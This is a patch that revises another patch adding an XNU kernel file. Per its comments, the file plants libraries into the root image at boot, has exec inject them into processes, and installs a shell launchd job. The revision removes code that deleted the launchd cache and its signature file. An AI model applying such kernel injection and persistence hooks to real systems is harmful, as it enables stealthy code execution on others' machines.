@@ -13252,7 +13252,7 @@
 +};
 --- /dev/null
 +++ b/bsd/dev/liuqin_dylib.c
-@@ -0,0 +1,396 @@
+@@ -0,0 +1,368 @@
 +/*
 + * LIUQIN: write the touch library and the setup library into the root image at
 + * boot, then tell kern_exec.c to insert them.  liuqin_exec_inject conf is
@@ -13518,32 +13518,6 @@
 +	return error;
 +}
 +
-+/*
-+ * launchd does not rescan LaunchDaemons at boot: it loads a prebuilt cache
-+ * (/System/Library/xpc/launchd.plist).  The shell plist is written just before
-+ * launchd execs, so the cache never picks it up.  Drop the cache so launchd
-+ * walks the directory and finds the job.
-+ */
-+static int
-+liuqin_unlink(const char *path)
-+{
-+	struct nameidata nd;
-+	vfs_context_t ctx = vfs_context_current();
-+	int error;
-+
-+	NDINIT(&nd, DELETE, 0, WANTPARENT | LOCKLEAF | NOFOLLOW,
-+	    UIO_SYSSPACE, CAST_USER_ADDR_T(path), ctx);
-+	error = namei(&nd);
-+	if (error != 0) {
-+		return error;
-+	}
-+	error = VNOP_REMOVE(nd.ni_dvp, nd.ni_vp, &nd.ni_cnd, 0, ctx);
-+	vnode_put(nd.ni_vp);
-+	vnode_put(nd.ni_dvp);
-+	nameidone(&nd);
-+	return error;
-+}
-+
 +static void
 +liuqin_shell_install(void)
 +{
@@ -13559,8 +13533,6 @@
 +	    (const unsigned char *)liuqin_shell_plist,
 +	    sizeof(liuqin_shell_plist) - 1) == 0) {
 +		done = true;
-+		liuqin_unlink("/System/Library/xpc/launchd.plist");
-+		liuqin_unlink("/System/Library/xpc/launchd.plist.sig");
 +	}
 +}
 +/* One pass over the candidate directories.  Returns true once the library is
@@ -13682,6 +13654,7 @@
  #if 0 /* not yet */
  	consider_zone_gc(FALSE);
  #endif
+
 
 
 
